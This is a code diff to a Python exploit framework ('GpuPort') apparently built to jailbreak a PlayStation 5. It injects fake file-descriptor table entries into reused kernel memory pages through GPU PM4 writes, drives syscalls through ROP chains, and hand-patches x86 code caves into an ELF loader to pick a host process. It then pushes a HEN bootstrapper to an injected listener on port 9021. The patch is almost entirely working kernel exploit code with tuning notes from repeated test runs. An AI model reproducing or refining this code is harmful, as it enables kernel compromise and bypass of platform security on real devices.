+                                     size=0x2FE0)
         q['pm4R'] = make_pm4_read(p24Addr, P756_DST + P756_VPLEN + p24pg * P756_SZ)
         q['note'] = (f'tailTry={idx+1}/{len(q["tails"])}|chunks={tail_chunks}|'
                      f'kBase=0x{kBase:x}|'
@@ -2880,35 +3193,43 @@ class GpuPort:
             region = tgt['region']; pg = tgt['pg']; s = tgt['s']
             off_dst = (0 if region == 'c2' else P756_VPLEN) + pg * P756_SZ
             snap = bytes(self.dst[off_dst:off_dst + P756_SZ])
-            # R11ao: verify the donor page still holds the dumped stale
-            # fd-table bytes right before writing.  If the kernel reused the
-            # freed frame in the meantime, skip it (writing 16KB would corrupt
-            # live memory and can hang/kill the GPU submit).
-            cur = self._read_target_page(region, pg)
-            if cur is None:
-                print(f'    inj {ti} {region}:p{pg}: page verify read failed')
-                return False
-            if cur != snap:
-                # R11bh: a live fdtable page may have changed entries since
-                # the dump (background fd open/close).  Allow injecting the
-                # updated page if it still holds enough rows with origFp;
-                # otherwise it was reused by unrelated memory -> skip.
-                orig_fp = q.get('origFp', 0)
-                crows = 0
-                off = s
-                while off + 0x30 <= P756_SZ:
-                    if u64(cur, off) == orig_fp:
-                        crows += 1
-                    off += 0x30
-                need = max(64, (tgt.get('count', 0) * 3) // 5)
-                if crows >= need:
-                    print(f'    inj {ti} {region}:p{pg}: page changed but '
-                          f'still fdtable (rows={crows}/{tgt.get("count", 0)}) '
-                          f'-> inject updated')
-                else:
-                    print(f'    inj {ti} {region}:p{pg}: page changed since '
-                          f'dump (reused) -> skip (rows={crows})')
-                    continue
+            live = bool(tgt.get('live'))
+            if live:
+                # PASO5: fp not present in previous dumps (new source dup2
+                # after old table retired) => page is live by construction.
+                # Do NOT issue the GPU page-verify read; use the dump snapshot.
+                cur = snap
+            else:
+                # Fallback (first level 2048 has no previous dump): R11ao
+                # verify the donor page still holds the dumped fd-table bytes.
+                cur = self._read_target_page(region, pg)
+                if cur is None:
+                    print(f'    inj {ti} {region}:p{pg}: page verify read failed')
+                    return False
+                if cur != snap:
+                    # R11bh: a live fdtable page may have changed entries since
+                    # the dump (background fd open/close).  Allow injecting the
+                    # updated page if it still holds enough rows with origFp;
+                    # otherwise it was reused by unrelated memory -> skip.
+                    orig_fp = q.get('origFp', 0)
+                    crows = 0
+                    off = s
+                    while off + 0x30 <= P756_SZ:
+                        if u64(cur, off) == orig_fp:
+                            crows += 1
+                        off += 0x30
+                    need = max(64, (tgt.get('count', 0) * 3) // 5)
+                    if crows >= need:
+                        print(f'    inj {ti} {region}:p{pg}: page changed but '
+                              f'still fdtable (rows={crows}/{tgt.get("count", 0)}) '
+                              f'-> inject updated')
+                    else:
+                        print(f'    inj {ti} {region}:p{pg}: page changed since '
+                              f'dump (reused) -> skip (rows={crows})')
+                        continue
+            # R11br: save the exact pre-injection page (R11bh may have
+            # injected an updated cur != dump snap) for exact restore.
+            tgt['_snap'] = bytes(cur)
             pb = bytearray(cur)
             nfit = min(len(kf), max(0, (P756_SZ - s) // 0x30))
             orig_fp = q.get('origFp', 0)
@@ -2922,7 +3243,8 @@ class GpuPort:
             first_flag = False
             if first:
                 print(f'    inj0: page {region}:p{pg} s=0x{s:x} '
-                      f'rows_written={nwrote}/{nfit} origFp=0x{orig_fp:x}')
+                      f'live={live} rows_written={nwrote}/{nfit} '
+                      f'origFp=0x{orig_fp:x}')
             dst_base = (P756_P2 if region == 'c2' else P756_P) + pg * P756_SZ
             descWB = make_pm4_write(P756_SRC, dst_base)
             if first:
@@ -2976,7 +3298,17 @@ class GpuPort:
                 break
         # R11aw: only the target where the early hit landed is a live fdtable
         # page; earlier injected targets were stale and must NOT be written
-        # back at restore (their frames may have been reused by the kernel).
+        # back at the final restore (their frames may have been reused).
+        # R11br: restore those stale injected targets IMMEDIATELY now (before
+        # post phases), reverting our 44 kfake rows while the frames are still
+        # ours; moto-76 left 4 stale pages injected for ~1.7s and died in the
+        # first post-phase body after remap_read (vmid read 0B/4.55s).
+        stale_inj = [t for t in injected if t is not hit_tgt]
+        if hit_tgt is not None and stale_inj:
+            if not self._restore_all_targets(q, 'stale-inj',
+                                             targets=stale_inj, do_ids=False):
+                print('    stale restore failed')
+                return False
         q['targets'] = [hit_tgt] if hit_tgt is not None else injected
         q['injN'] = len(injected)
         print(f'    injection complete: {q["injOk"]}/{q["injN"]} targets injected; '
@@ -3110,12 +3442,14 @@ class GpuPort:
                     # fake-ioctl stage fault; settle + re-push so page24 is
                     # surely landed before the body stage uses fake fds.
                     if dt_push > 0.10:
+                        # R11bk: slow push24 (0.482s en 29/53) precede
+                        # siempre a fault/EOF; no repush ciego (otra
+                        # escritura de 16KB al frame reutilizado empeora
+                        # el estado).  Abortar ya.
                         print(f'    push24 attempt {attempt}: slow '
-                              f'{dt_push:.3f}s -> settle 0.30s' +
-                              (' + repush' if attempt < 4 else ''))
-                        time.sleep(0.30)
-                        if attempt < 4:
-                            continue
+                              f'{dt_push:.3f}s -> abort (page24 frame '
+                              f'likely reused; no repush)')
+                        return False
                     return True
                 print(f'    push24 attempt {attempt}: recv={s64(v[0])}/'
                       f'{s64(v[1])} submit={s64(v[2])} sleep={s64(v[3])} retry')
@@ -3206,34 +3540,52 @@ class GpuPort:
         a &= M64; b &= M64
         self.q['kpRd'] = [a, (a + 4) & M64, b, (b + 4) & M64]
 
-    def _restore_all_targets(self, q, reason):
+    def _restore_all_targets(self, q, reason, targets=None, do_ids=True):
         a = self.arena
-        targets = q.get('targets', [])
+        if targets is None:
+            targets = q.get('targets', [])
         print(f'    restore ({reason}): {len(targets)} targets')
         idx = 0
+        kf_len = len(q.get('kfakeVals', []))
         while idx < len(targets):
             batch = targets[idx:idx + 16]
             payload_parts = []
+            metas = []
             for tgt in batch:
                 region = tgt['region']; pg = tgt['pg']
+                s = tgt.get('s', 0)
                 off_dst = (0 if region == 'c2' else P756_VPLEN) + pg * P756_SZ
-                snap = self.dst[off_dst:off_dst + P756_SZ]
                 dst_base = (P756_P2 if region == 'c2' else P756_P) + pg * P756_SZ
-                desc = make_pm4_write(P756_SRC, dst_base)
+                # R11bl: restore ONLY the row window modified by injection
+                # (rows from s, nfit entries); avoid 16KB write and avoid
+                # reverting live fds changed since dump outside that window.
+                nfit = min(kf_len, max(0, (P756_SZ - s) // 0x30))
+                if nfit > 0:
+                    start = max(0, s - 8)
+                    slen = min(P756_SZ - start, nfit * 0x30)
+                else:
+                    start = 0; slen = P756_SZ
+                srcbuf = tgt.get('_snap')
+                if srcbuf is not None:
+                    snap = srcbuf[start:start + slen]
+                else:
+                    snap = self.dst[off_dst + start:off_dst + start + slen]
+                desc = make_pm4_write(P756_SRC, dst_base + start, size=slen)
                 payload_parts.append(snap + desc)
+                metas.append((slen, start))
             payload = b''.join(payload_parts)
             n = len(batch)
             report_len = n * 4 * 8
-            def builder(stage_addr, next_addr, n=n):
+            def builder(stage_addr, next_addr, n=n, metas=metas):
                 r = self.new_rop(stage_addr)
                 rep = self.rep_addr(stage_addr)
                 ro = 0
-                for _ in range(n):
-                    self.recv_into(r, P756_SRC, P756_SZ, out=rep + ro); ro += 8
+                for slen, _start in metas:
+                    self.recv_into(r, P756_SRC, slen, out=rep + ro); ro += 8
                     self.recv_into(r, P756_CMD, 0x1c, out=rep + ro); ro += 8
                     self.sc(r, 54, q['gcFd'], P756_GC_SUBMIT,
                             a + F_SUBWRITE, out=rep + ro); ro += 8
-                    self.sc(r, 240, a + F_SLEEP50, 0, out=rep + ro); ro += 8
+                    self.sc(r, 240, a + F_TS, 0, out=rep + ro); ro += 8
                 self.finish(r, stage_addr, next_addr, ro)
                 return wrap(r.build(), stage_addr)
             rep = self.send_and_wait(self.cur_stage, builder, payload,
@@ -3243,6 +3595,8 @@ class GpuPort:
                 return False
             idx += n
             print(f'    restore: {idx}/{len(targets)} targets restored')
+        if not do_ids:
+            return True
         def builder_ids(stage_addr, next_addr):
             r = self.new_rop(stage_addr)
             rep = self.rep_addr(stage_addr)
@@ -3269,38 +3623,24 @@ class GpuPort:
         close_enabled = (start > 0 and end >= start and cnt == expected)
         print(f'    cleanup: fds {start}..{end} cnt={cnt} expected={expected} '
               f'closeEnabled={close_enabled}')
-        if close_enabled:
-            cur = start
-            while cur <= end:
-                n = min(690, end - cur + 1)
-                def builder(stage_addr, next_addr, cur=cur, n=n):
-                    r = self.new_rop(stage_addr)
-                    rep = self.rep_addr(stage_addr)
-                    for i in range(n):
-                        self.sc(r, 6, cur + i)
-                    self.finish(r, stage_addr, next_addr, 0)
-                    return wrap(r.build(), stage_addr)
-                self.send_and_wait(self.cur_stage, builder, b'', 0,
-                                   timeout=15)
-                cur += n
-                print(f'    cleanup: closed to {cur-1}')
-        fds = []
-        seen = set()
+        # R11bp: never close setup/GPU fds here.  In moto-73 firstDup=67 <
+        # shm/xfer/shm2/sv/zero (75..85), so the old dup-range loop closed
+        # them while gcFd=65 stayed open, and the process died before the
+        # final setup-close stage (10053).  Setup fds are left open after
+        # post phases (cosmetic); closing gcFd/shm is risky/no longer useful.
+        # R11bq: cleanup de fds ELIMINADO (no-op).  Cerrar dups/setup tras
+        # post phases es cosmetico: el ROP thread parkea y HEN se envia por
+        # socksrv :9021 (externo); fds >=2049 libres y RLIMIT 13952.  En 73
+        # murio al cerrar setup fds y en 74 al cerrar el chunk 3 de dups;
+        # dejar todo abierto elimina ambos modos de muerte.
+        protect = set()
         for key in ('gcFd', 'shmFd', 'shm2Fd', 'xferFd', 'sv0', 'sv1',
                     'zeroFd'):
             fd = q.get(key, -1)
-            if fd >= 0 and fd not in seen and not (start <= fd <= end):
-                fds.append(fd); seen.add(fd)
-        def builder_close(stage_addr, next_addr, fds=fds):
-            r = self.new_rop(stage_addr)
-            rep = self.rep_addr(stage_addr)
-            for fd in fds:
-                self.sc(r, 6, fd)
-            self.finish(r, stage_addr, next_addr, 0)
-            return wrap(r.build(), stage_addr)
-        if fds:
-            self.send_and_wait(self.cur_stage, builder_close, b'', 0, timeout=10)
-        print(f'    cleanup done; closed setup fds {fds}')
+            if fd >= 0:
+                protect.add(fd)
+        print(f'    cleanup done; fds left open (no closes; setup='
+              f'{sorted(protect)})')
 
     def _build_elf_image(self, rxa):
         import os
@@ -3501,9 +3841,13 @@ class GpuPort:
                         'c6803e0075d54489c0c331c0c3')
             img[0x5F400:0x5F400 + len(bytes.fromhex(wrap_hex))] = \
                 bytes.fromhex(wrap_hex)
-            # R11bg: fallback targets (SceRedisServer absent on FW 14.00
-            # cold boot; SceRemotePlay and SceUpdatePupUtil are present).
-            fb = b'SceRemotePlay\x00SceUpdatePupUtil\x00\x00'
+            # R11bg: fallback target (SceRedisServer absent on FW 14.00 cold
+            # boot; SceRemotePlay works historically: 47/48/63/66/67/68).
+            # R11bu: drop SceUpdatePupUtil: moto-82 first-match picked it
+            # (appears before SceRemotePlay in kinfo) and HEN failed LNC
+            # EALREADY; SceUpdatePupUtil never worked as target.  With
+            # cave5 first-match: SceRedisServer if present, else SceRemotePlay.
+            fb = b'SceRemotePlay\x00\x00'
             img[0x5F4C0:0x5F4C0 + len(fb)] = fb
             c3_hex = '4c893519cbffffc705f3daffff00000000e98d0bfaff'
             img[0x5F500:0x5F500 + len(bytes.fromhex(c3_hex))] = \
@@ -3535,6 +3879,83 @@ class GpuPort:
             img[c4:c4 + len(b4)] = b4
             _patch(0xADA2, bytes.fromhex('488b45d04885'),
                    b'\xe9' + _p32(c4 - (0xADA2 + 5)) + b'\x90')
+            # R11bt: the find_pid loop keeps the LAST strcmp match (cmovne
+            # after each process).  Wrapper R11bg accepts SceRedisServer plus
+            # SceRemotePlay/SceUpdatePupUtil; when fallbacks are present
+            # (they appear later in kinfo order) the last match was
+            # SceRemotePlay even though SceRedisServer existed.  SceRemotePlay
+            # sometimes already has LNC initialized -> HEN initialize returns
+            # EALREADY 0x80020025 -> HEN-FAIL (moto-78/79).  Patch the loop to
+            # keep the FIRST accepted match: SceRedisServer if present, else
+            # SceRemotePlay (SceUpdatePupUtil dropped by R11bu).
+            c5 = 0x5F700
+            assert c4 + len(b4) <= c5
+            c5code = bytearray()
+            c5code += bytes.fromhex('85c0')       # test eax,eax
+            c5code += b'\x75\x05'               # jne keep_prev (c5+9)
+            c5code += bytes.fromhex('4539ec')     # cmp r12d,r13d (pid,mypid)
+            c5code += b'\x75\x12'               # jne found (c5+27)
+            c5code += bytes.fromhex('4589f4')     # mov r12d,r14d (prev)
+            c5code += bytes.fromhex('483b5dc0')   # cmp rbx,[rbp-0x40]
+            c5code += bytes.fromhex('0f82') + _p32(0xADC0 - (c5 + 22))
+            c5code += b'\xe9' + _p32(0xADFB - (c5 + 27))
+            c5code += b'\xe9' + _p32(0xADFB - (c5 + 32))
+            assert len(c5code) == 32
+            img[c5:c5 + len(c5code)] = c5code
+            _patch(0xADE0, bytes.fromhex('4539ec450f'),
+                   b'\xe9' + _p32(c5 - (0xADE0 + 5)))
+            # R11bv: target depends on console state.  moto-84 (eboot.bin
+            # game/app running, 72 procs) chose SceRedisServer via R11bt and
+            # HEN failed LNC EALREADY; moto-64 same eboot state pre-R11bt
+            # targeted SceRemotePlay and HEN_LIVE.  Without eboot.bin,
+            # SceRedisServer succeeds (81/83); if absent use SceRemotePlay
+            # (47/48/63/...).  Rule: eboot.bin present -> skip SceRedisServer
+            # (fall through to SceRemotePlay fallback); else first accepted
+            # match (SceRedisServer if present, else SceRemotePlay).
+            # Implementation: wrapper sets FLAG=1 when tdname==eboot.bin;
+            # exact SceRedisServer match returns nonzero if FLAG=1 so the
+            # cave5 first-match loop continues to SceRemotePlay fallback.
+            FLAG = 0x5EE10
+            EBOOT = 0x5F4E0
+            img[EBOOT:EBOOT + 10] = b'eboot.bin\x00'
+            # cave6 at 0x5F800: wrapper prologue + eboot check + jmp 0x5F406
+            c6 = 0x5F800
+            cb = bytearray()
+            cb += bytes.fromhex('4989fa')      # mov r10,rdi
+            cb += bytes.fromhex('4989f3')      # mov r11,rsi
+            cb += bytes.fromhex('488d35') + _p32(EBOOT - (c6 + len(cb) + 7))
+            cb += bytes.fromhex('31c9')        # xor ecx,ecx
+            loop_off = len(cb)
+            cb += bytes.fromhex('410fb6040b')  # movzx eax,[r11+rcx]
+            cb += bytes.fromhex('0fb6140e')    # movzx edx,[rsi+rcx]
+            cb += bytes.fromhex('39d0')        # cmp eax,edx
+            cb += b'\x75\x0f'               # jne not_eboot (offset 42)
+            cb += bytes.fromhex('85c0')        # test eax,eax
+            cb += b'\x74\x04'               # je set_flag (offset 35)
+            cb += bytes.fromhex('ffc1')        # inc ecx
+            cb += b'\xeb\xeb'               # jmp loop (offset 15)
+            assert len(cb) == 36
+            cb += bytes.fromhex('c605') + _p32(FLAG - (c6 + len(cb) + 7)) + b'\x01'
+            assert len(cb) == 43
+            cb += b'\xe9' + _p32(0x5F406 - (c6 + len(cb) + 5))
+            assert len(cb) == 48
+            img[c6:c6 + len(cb)] = cb
+            _patch(0x5F400, bytes.fromhex('4989fa4989'),
+                   b'\xe9' + _p32(c6 - (0x5F400 + 5)))
+            # cave7 at 0x5F780: exact-match return checks FLAG; fallback
+            # SceRemotePlay return0 is redirected to 0x5F4A0 (xor eax;ret).
+            c7 = 0x5F780
+            cb7 = bytearray()
+            cb7 += bytes.fromhex('803d') + _p32(FLAG - (c7 + 7)) + b'\x00'
+            cb7 += b'\x75\x03'               # jne reject (mov eax,1)
+            cb7 += bytes.fromhex('31c0c3')     # xor eax,eax; ret
+            cb7 += bytes.fromhex('b801000000c3')  # mov eax,1; ret
+            assert len(cb7) == 18
+            img[c7:c7 + len(cb7)] = cb7
+            assert img[0x5F49C:0x5F49F] == bytes.fromhex('31c0c3')
+            img[0x5F49C:0x5F4A1] = b'\xe9' + _p32(c7 - (0x5F49C + 5))
+            _patch(0x5F47E, bytes.fromhex('741c'), b'\x74\x25')
+            img[0x5F4A5:0x5F4A8] = bytes.fromhex('31c0c3')
             _patch(0x9080, bytes.fromhex('4889dfff15'),
                    b'\xe9' + _p32(0x5F100 - (0x9080 + 5)))
             for va, code in ((0x9199, -211), (0x922D, -212),
@@ -4378,6 +4799,10 @@ class GpuPort:
                         to_verify()
                     continue
                 if step == 'call':
+                    # R11cf: payload call INMEDIATO (sin wait ROP previo).  El
+                    # thread ROP/pid 57 puede morir ~2.5-3 s; el socksrv :9021
+                    # queda en el target y auto_send_hen reintenta el HEN
+                    # hasta que el boot este listo (early-LNC retry).
                     # Build payload_args in sPage (0x300 zeroed)
                     sp = bytearray(0x300)
                     getpid_ptr = (self.LK + P756_SYMS_SYS['getpid']) & M64
@@ -4431,6 +4856,8 @@ class GpuPort:
                               f'sysctl_size={tsize} first_struct={fstr} '
                               f'first_pid={fpid} names={names} '
                               f'has_SceRedisServer={has}')
+                        q['payloadNames'] = names
+                        q['payloadProcCount'] = (tsize // fstr) if fstr else fpid
                     else:
                         print(f'    payload diag missing ({len(diag)}B)')
                     eax = s64(u64(rep, 8))
@@ -4539,8 +4966,287 @@ class GpuPort:
               f'rootFinal={q.get("dbgRootFinal")}')
         return q['phase'] == 'done'
 
+    def proc_list_once(self, timeout=15, chunk_timeout=10):
+        """R11cb: sysctl(202, MIB {1,14,8,0}, oldp=arena+F_PROCLIST,
+        oldlenp=&size (init PROCLIST_MAX), newp=NULL, r9=0) via ROP.
+        Devuelve (ret, size, names_completos) o None.  Lee el buffer en
+        chunks PROCLIST_CHUNK y parsea kinfo_proc (stride KINFO_PROC_SIZE,
+        tdname en +0x1BF).  R11cj: chunk_timeout para heartbeats cortos."""
+        a = self.arena
+        buf_addr = a + F_PROCLIST
+        cap = PROCLIST_MAX
+        lens = []
+        off = 0
+        while off < cap:
+            ln = min(PROCLIST_CHUNK, cap - off)
+            lens.append(ln); off += ln
+        def build(stage_addr, next_addr):
+            r = self.new_rop(stage_addr)
+            rep = self.rep_addr(stage_addr)
+            r.pop_rax(cap)
+            self.store(r, rep + 0x08)   # oldlenp inicial = capacidad
+            self.clear_r9(r)
+            r.align()
+            r.set_r8(0)
+            name_slot = r.pos() + 8
+            r.pop_rdi(0)
+            r.pop_rsi(4)
+            r.pop_rdx(buf_addr)
+            r.pop_rcx(rep + 0x08)
+            r.qw(self.LK + SYSCALL_STUBS[202])
+            self.store(r, rep + 0x00)
+            xoff = 0
+            extra = []
+            for ln in lens:
+                extra.append((buf_addr + xoff, ln)); xoff += ln
+            self.finish(r, stage_addr, next_addr, 0x10, extra=extra)
+            name_off = r.place(struct.pack('<4i', 1, 14, 8, 0))
+            r.set(name_slot, r.addr(name_off))
+            return wrap(r.build(), stage_addr)
+        rep = self.send_and_wait(self.cur_stage, build, b'', 0x10,
+                                 timeout=timeout)
+        if len(rep) != 0x10:
+            print(f'    boot wait: proc list report missing ({len(rep)}B)')
+            return None
+        parts = []
+        for ln in lens:
+            b = self.recv_n(ln, chunk_timeout)
+            if len(b) != ln:
+                print(f'    boot wait: proc buffer missing ({len(b)}/{ln}B)')
+                return None
+            parts.append(b)
+        buf = b''.join(parts)
+        ret = s64(u64(rep, 0)); size = u64(rep, 8)
+        names = []
+        if ret == 0 and size >= KINFO_PROC_SIZE:
+            n = min(size // KINFO_PROC_SIZE, cap // KINFO_PROC_SIZE)
+            for i in range(n):
+                o = i * KINFO_PROC_SIZE + 0x1BF
+                names.append(buf[o:o + 32].split(b'\x00', 1)[0]
+                             .decode('latin1', 'replace'))
+        return ret, size, names
 
-def auto_send_hen(ps5_ip, artifacts_dir='/artifacts', log=print):
+    def postcall_boot_gate(self):
+        """R11cj: red de seguridad post-payload-call (HIT TARDIO).
+        Decide si enviar HEN segun la lista COMPLETA de procesos:
+          - full>=4 (FULL_BOOT_MARKERS subset) -> True (enviar HEN).
+            Positivo valido desde bootProbeNames (completo) o payloadNames
+            truncado (ver los 4 marcadores ya prueba que estan).
+          - full<4 -> log + heartbeats proc_list_once cada
+            MOTO_POSTCALL_STEP (def 0.25s) hasta full>=4 o
+            MOTO_POSTCALL_WAIT (def 4s); probe con timeout corto
+            MOTO_POSTCALL_PROBE_TIMEOUT (def 1s).
+            Si full>=4: guarda bootProbeNames/Procs frescos -> True.
+            Si probe FALLIDO (canal muerto) o timeout: log C' y False
+            (NO enviar bootstrapper; no tocar boot_state).
+        Negativo con payloadNames truncado: el primer heartbeat usa
+        proc_list_once (lista completa) para decidir, no el diag truncado.
+        """
+        import os
+        q = self.q
+
+        def _markers(names):
+            return sorted(set(names or []) & FULL_BOOT_MARKERS)
+
+        # Positivo directo (sin heartbeats): 4 marcadores ya visibles.
+        for key, pkey in (('bootProbeNames', 'bootProbeProcs'),
+                          ('payloadNames', 'payloadProcCount')):
+            nm = q.get(key)
+            if nm and FULL_BOOT_MARKERS.issubset(set(nm)):
+                print(f'    post-call: full={_markers(nm)} '
+                      f'procs={q.get(pkey)} -> enviar HEN directo')
+                return True
+        # full<4 (o truncado): heartbeats con lista completa.
+        if q.get('bootProbeNames'):
+            names0 = q.get('bootProbeNames') or []
+            procs0 = q.get('bootProbeProcs')
+        else:
+            names0 = q.get('payloadNames') or []
+            procs0 = q.get('payloadProcCount')
+        full0 = _markers(names0)
+        try:
+            step_s = float(os.environ.get('MOTO_POSTCALL_STEP', '0.25'))
+        except Exception:
+            step_s = 0.25
+        if step_s <= 0:
+            step_s = 0.1
+        try:
+            wait_s = float(os.environ.get('MOTO_POSTCALL_WAIT', '4'))
+        except Exception:
+            wait_s = 4.0
+        if wait_s < 0:
+            wait_s = 0.0
+        try:
+            probe_to = float(os.environ.get(
+                'MOTO_POSTCALL_PROBE_TIMEOUT', '1.0'))
+        except Exception:
+            probe_to = 1.0
+        if probe_to <= 0:
+            probe_to = 1.0
+        print(f'    post-call: full<4 (full={full0} procs={procs0}) -> '
+              f'heartbeats {step_s:.2f}s (max {wait_s:.1f}s)')
+        t0 = time.time()
+        probe = 0
+        last_procs = procs0
+        last_full = full0
+        while True:
+            elapsed = time.time() - t0
+            if elapsed + 1e-9 >= wait_s:
+                break
+            slp = min(step_s, max(0.0, wait_s - elapsed))
+            if slp > 0:
+                time.sleep(slp)
+            probe += 1
+            res = self.proc_list_once(timeout=probe_to,
+                                      chunk_timeout=probe_to)
+            elapsed = time.time() - t0
+            if res is None:
+                print(f'    post-call: probe FALLIDO en probe={probe} '
+                      f'(t={elapsed:.2f}s) canal muerto')
+                print(f"    post-call: NO ENVIO HEN (clase C': canal muerto "
+                      f't={elapsed:.2f}s procs={last_procs} '
+                      f'full={last_full}) -> sin boot_state')
+                return False
+            ret, size, pnames = res
+            last_procs = ((size // KINFO_PROC_SIZE)
+                          if (ret == 0 and size >= KINFO_PROC_SIZE) else None)
+            nset = set(pnames)
+            last_full = sorted(nset & FULL_BOOT_MARKERS)
+            settled = FULL_BOOT_MARKERS.issubset(nset)
+            q['bootProbeNames'] = pnames
+            q['bootProbeProcs'] = last_procs
+            q['bootProbeSettled'] = settled
+            q['bootWaitProcs'] = last_procs
+            print(f'    post-call: heartbeat probe={probe} '
+                  f't={elapsed:.2f}s procs={last_procs} full={last_full}')
+            if settled:
+                print(f'    post-call: settled en t={elapsed:.2f}s '
+                      f'(procs={last_procs} full={last_full}) -> enviar HEN')
+                return True
+        elapsed = time.time() - t0
+        print(f"    post-call: NO ENVIO HEN (clase C': timeout "
+              f't={elapsed:.2f}s procs={last_procs} full={last_full}) '
+              '-> sin boot_state')
+        return False
+
+    def wait_boot_settled_before_call(self):
+        """R11cb/cc/ce: espera host-side hasta que la lista COMPLETA de kinfo
+        contenga FULL_BOOT_MARKERS (4 daemons; sin SceVideoCore2K).
+        R11cf: YA NO se invoca en step 'call' (un probe sin respuesta pierde
+        la carrera con la vida de pid 57); se conserva para diagnostico/smoke.
+        Gate:
+        el conteo solo no vale (moto-95: 76 transitorio -> 72 real).  R11cc:
+        sin sleeps largos: MOTO_BOOT_STEP 0.25s y un stage ROP de probe en
+        cada paso (moto-96/93b murieron tras sleep host de 5s).  Guarda
+        q['bootProbeNames'], q['bootProbeProcs'], q['bootProbeSettled'].
+        MOTO_BOOT_WAIT 90s (0=off)."""
+        import os
+        try:
+            wait_s = float(os.environ.get('MOTO_BOOT_WAIT', '90'))
+        except Exception:
+            wait_s = 90.0
+        try:
+            step_s = float(os.environ.get('MOTO_BOOT_STEP', '0.25'))
+        except Exception:
+            step_s = 0.25
+        if wait_s <= 0:
+            print('    boot wait: skipped (MOTO_BOOT_WAIT<=0)')
+            return None
+        if step_s <= 0:
+            step_s = 0.1
+        t0 = time.time()
+        attempt = 0
+        procs = None
+        full = []
+        while True:
+            attempt += 1
+            res = self.proc_list_once()
+            if res is None:
+                print(f'    boot wait: probe FALLIDO en probe={attempt} '
+                      f'(t={time.time() - t0:.2f}s) tras procs={procs} full={full}; '
+                      'canal muerto -> payload call sin espera')
+                return None
+            ret, size, names = res
+            procs = (size // KINFO_PROC_SIZE) if (ret == 0 and size >= KINFO_PROC_SIZE) else None
+            nset = set(names)
+            full = sorted(nset & FULL_BOOT_MARKERS)
+            settled = FULL_BOOT_MARKERS.issubset(nset)
+            elapsed = time.time() - t0
+            self.q['bootProbeNames'] = names
+            self.q['bootProbeProcs'] = procs
+            self.q['bootProbeSettled'] = settled
+            if settled:
+                print(f'    boot wait: probe={attempt} procs={procs} '
+                      f'(size={size}) full={full} settled -> payload call ahora '
+                      f'(t={elapsed:.2f}/{wait_s:.1f}s)')
+                self.q['bootWaitProcs'] = procs
+                self.q['bootSettledAtCall'] = True
+                return procs
+            if elapsed >= wait_s or attempt > 4000:
+                print(f'    boot wait: TIMEOUT probe={attempt} ret={ret} '
+                      f'size={size} procs={procs} full={full} '
+                      f'(t={elapsed:.2f}/{wait_s:.1f}s) -> payload call igual')
+                self.q['bootWaitProcs'] = procs
+                self.q['bootSettledAtCall'] = False
+                return procs
+            slp = min(step_s, max(0.0, wait_s - elapsed))
+            print(f'    boot wait: probe={attempt} ret={ret} size={size} '
+                  f'procs={procs} full={full} (t={elapsed:.2f}/{wait_s:.1f}s) -> '
+                  f'sleep {slp:.2f}s')
+            time.sleep(slp)
+
+
+def probe_post_death(ps5_ip, log=print):
+    """R11bx sonda PC-only: tras fallo de post phases, comprobar listeners
+    TCP para localizar hasta donde llego el payload:
+      9021 socksrv del elfldr inyectado en el target
+      5055 health HEN, 9048 HEN
+    Solo connect/close (timeout 0.4s); no envia nada ni modifica estado."""
+    import socket
+    if not ps5_ip:
+        return {}
+    st = {}
+    for port in (9021, 5055, 9048):
+        so = socket.socket(); so.settimeout(0.4)
+        try:
+            so.connect((ps5_ip, port)); st[port] = True
+        except Exception:
+            st[port] = False
+        finally:
+            so.close()
+    log(f'[SONDA] post-fallo TCP: 9021={"open" if st[9021] else "closed"} '
+        f'5055={"open" if st[5055] else "closed"} '
+        f'9048={"open" if st[9048] else "closed"}')
+    if st[9021]:
+        log('[SONDA] 9021 open -> elfldr inyectado en target sigue vivo; '
+            'payload murio despues (detach/return)')
+    else:
+        log('[SONDA] 9021 closed -> payload murio antes de levantar socksrv '
+            '(pt_attach/inject)')
+    return st
+
+
+def boot_phase_info(proc_names, proc_count):
+    """R11by: fase de arranque segun payload diag (proc_names/proc_count).
+    Evidencia moto-47..100: EALREADY en boot intermedio; estado con 4
+    daemons (fs_cleaner/SceDiscordDaemon/SceVrTrackerDaemon/
+    SceSystemLogger2) dio HEN_LIVE (moto-57, 75 procs sin SceVideoCore2K).
+    SceVideoCore2K (76o proc) llega ~6 s despues y no es necesario."""
+    names = set(proc_names or [])
+    full = sorted(names & FULL_BOOT_MARKERS)
+    try:
+        pc = int(proc_count) if proc_count is not None else None
+    except Exception:
+        pc = None
+    # R11cb: settled = 5 marcadores en la lista COMPLETA o count>=76 (solo
+    # heuristica para llamadas con payloadNames truncado / sin probe).
+    settled = (FULL_BOOT_MARKERS <= names) or (
+        pc is not None and pc >= FULL_BOOT_PROCS)
+    return {'settled': settled, 'procs': pc, 'full_markers': full}
+
+
+def auto_send_hen(ps5_ip, artifacts_dir='/artifacts', log=print,
+                  proc_names=None, proc_count=None):
     """Send kstuff + AniketosHEN 2.1 bootstrapper to socksrv :9021.
 
     Mirrors kraken-http-host/host.py auto-HEN flow without needing host.py
@@ -4571,6 +5277,13 @@ def auto_send_hen(ps5_ip, artifacts_dir='/artifacts', log=print):
     if not os.path.isfile(boot):
         log(f'[AUTO-HEN] bootstrapper missing: {boot}')
         return False
+    binfo = boot_phase_info(proc_names, proc_count)
+    if proc_names is not None or proc_count is not None:
+        log(f'[AUTO-HEN] boot state: procs={binfo["procs"]} '
+            f'settled={binfo["settled"]} full={binfo["full_markers"]}')
+        if not binfo['settled']:
+            log('[AUTO-HEN] AVISO boot intermedio (<full): riesgo LNC '
+                'EALREADY/IPMI (fase arranque); envio inmediato (9021 efimero)')
 
     def port_open(port, timeout=0.3):
         s = socket.socket(); s.settimeout(timeout)
@@ -4619,6 +5332,9 @@ def auto_send_hen(ps5_ip, artifacts_dir='/artifacts', log=print):
         time.sleep(1.0)
         return ok
 
+    lnc_ea = {'v': False}
+    lnc_init_fail = {'v': False}
+
     def send_boot_once(tag=''):
         data = open(boot, 'rb').read()
         log(f'[AUTO-HEN] {tag}sending {os.path.basename(boot)} ({len(data)}B)')
@@ -4636,7 +5352,17 @@ def auto_send_hen(ps5_ip, artifacts_dir='/artifacts', log=print):
                 while b'\n' in buf:
                     line, buf = buf.split(b'\n', 1)
                     txt = line.decode('utf-8', 'replace').strip()
-                    if txt: log('[HEN] ' + txt)
+                    if txt:
+                        log('[HEN] ' + txt)
+                        if '0x80020025' in txt:
+                            lnc_ea['v'] = True
+                        # R11cf: initialize fallo (EALREADY/ESRCH) = boot aun
+                        # no listo; HEN no llega a levantar util -> reintentar
+                        if (('initialize:' in txt and
+                                ('0x80020025' in txt or '0x80020003' in txt))
